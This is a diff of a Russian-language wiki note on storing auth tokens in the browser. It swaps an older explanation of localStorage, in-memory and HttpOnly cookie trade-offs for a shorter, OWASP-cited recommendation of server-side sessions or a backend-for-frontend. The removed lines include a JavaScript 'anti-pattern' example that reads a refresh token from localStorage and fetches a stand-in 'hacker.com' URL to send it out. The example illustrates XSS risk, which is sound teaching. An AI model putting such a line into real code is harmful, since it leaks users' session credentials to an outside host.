@@ -1,61 +1,22 @@
-# Token Storage (Хранение токенов на клиенте)
+# Хранение токенов и сессии
 
-## Суть и решаемая боль
-Когда бэкенд выдает фронтенду токены (Access и Refresh), возникает главный вопрос: **где их хранить?** 
-Если сохранить неправильно, токены украдут хакеры, и у вас будет утечка данных. Боль заключается в выборе из двух зол: защита от XSS (Cross-Site Scripting) или защита от CSRF (Cross-Site Request Forgery).
+Выбор зависит от архитектуры входа, границ origin, необходимости SSR и срока жизни сессии. Для веб-приложения с серверной частью разумная отправная точка — серверная сессия или BFF. Сервер хранит токены доступа к upstream, браузер получает ограниченную сессионную cookie. [OWASP Session Management](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html)
 
-## Как это работает на практике
+| Вариант | Свойства и меры |
+| --- | --- |
+| Cookie с `HttpOnly`, `Secure`, подходящим `SameSite` | `HttpOnly` ограничивает чтение cookie из JavaScript. Запросы со страницы по-прежнему могут использовать сессию. Для изменений состояния добавь CSRF-защиту. Сужай область cookie и сделай отзыв сессии на сервере |
+| Access token в памяти | Перезагрузка сбрасывает токен. Выполняющийся код страницы может использовать параметры авторизации. Ограничивай жизненный цикл и область токена |
+| `localStorage`, `sessionStorage`, IndexedDB | Доступны коду origin. Для идентификаторов сессии и долгоживущих секретов выбери архитектуру, где их не нужно держать в таком хранилище |
 
-Есть три основных места для хранения, каждое со своими трейдоффами.
+[OWASP HTML5 Security](https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html) · [OWASP CSRF Prevention](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html)
 
 ```mermaid
-graph TD
-    Tokens[Куда положить токены?]
-    
-    Tokens --> LocalStorage[LocalStorage / SessionStorage]
-    LocalStorage -->|Плюс| Easy[Удобно, переживает релоад]
-    LocalStorage -->|Минус| XSS[Уязвимо к XSS атакам]
-    
-    Tokens --> Memory[In-Memory Variable (Redux / Context)]
-    Memory -->|Плюс| SafeXSS[Защищено от XSS]
-    Memory -->|Минус| Erase[Стирается при F5 / вкладках]
-    
-    Tokens --> Cookie[HttpOnly Cookie]
-    Cookie -->|Плюс| UltraSafe[Максимальная защита от XSS]
-    Cookie -->|Минус| CSRF[Уязвимо к CSRF, сложный CORS]
+flowchart LR
+    Browser["Браузер · сессионная cookie"] --> BFF["BFF · сессия, права, CSRF"]
+    BFF --> Tokens["Серверное хранилище токенов"]
+    BFF --> Upstream["Защищённый API"]
 ```
 
-## Примеры кода и подходы
+При OAuth-входе используй поддерживаемую библиотеку, Authorization Code и PKCE согласно типу клиента. Проверь logout и переключение аккаунта, отзыв серверной сессии, разделение приватных кешей и отсутствие токенов в URL, клиентской телеметрии и статическом бандле. [RFC 9700](https://www.rfc-editor.org/rfc/rfc9700.html)
 
-**Антипаттерн 1 (Refresh Token в LocalStorage):**
-```javascript
-// САМАЯ ЧАСТАЯ И ОПАСНАЯ ОШИБКА
-// Если на сайте есть XSS (например, вредоносный npm-пакет или дыра в React dangerouslySetInnerHTML),
-// хакер выполнит:
-const stolenRefresh = localStorage.getItem('refreshToken');
-fetch('http://hacker.com/steal?token=' + stolenRefresh);
-// Хакер получает вечный доступ к аккаунту!
-```
-
-**Паттерн: Раздельное хранение (Золотая середина):**
-1. **Refresh Token** живет *только* в `HttpOnly Secure Cookie` (устанавливается бэкендом). JS не имеет к нему доступа. Защита от XSS.
-2. **Access Token** живет в `In-Memory` (переменная в JS / Zustand / Redux) и живет 15 минут.
-   
-```javascript
-// На старте приложения делаем тихий запрос за Access Токеном
-const initAuth = async () => {
-    try {
-        // Браузер сам прикрепит HttpOnly куку с Refresh токеном
-        const res = await api.post('/refresh-token');
-        // Сохраняем Access Token только в память!
-        setInMemoryAccessToken(res.data.accessToken); 
-    } catch {
-        // Куки нет или протухла -> юзер гость
-    }
-}
-```
-
-## Неочевидные нюансы и трейдоффы
-- **Угроза XSS переоценена?** В современных фреймворках (React, Vue) XSS сделать сложно, так как они экранируют вывод из коробки. Однако, один кривой `dangerouslySetInnerHTML` или уязвимый NPM-пакет сводят эту защиту на нет. Если вы храните Access Token в LocalStorage — смиритесь с тем, что при XSS его украдут.
-- **Backend-For-Frontend (BFF):** Самый современный и безопасный подход (используется в NextAuth.js). SPA вообще не видит токенов. Бэкенд-прослойка (Next.js API Routes) хранит токены в зашифрованной HttpOnly куке и сама занимается прикреплением Bearer токенов при проксировании запросов на основной API.
-- **Что делать с вкладками?** Если хранить Access Token в In-Memory, то при открытии новой вкладки юзер будет "разлогинен", пока не отработает `/refresh-token` (мигание UI). Решается через лоадеры или использование `Web Worker` для хранения стейта.
+[[Session Based Authentication]] · [[CSRF (Web Security)|CSRF]] · [[BFF Backend For Frontend]]
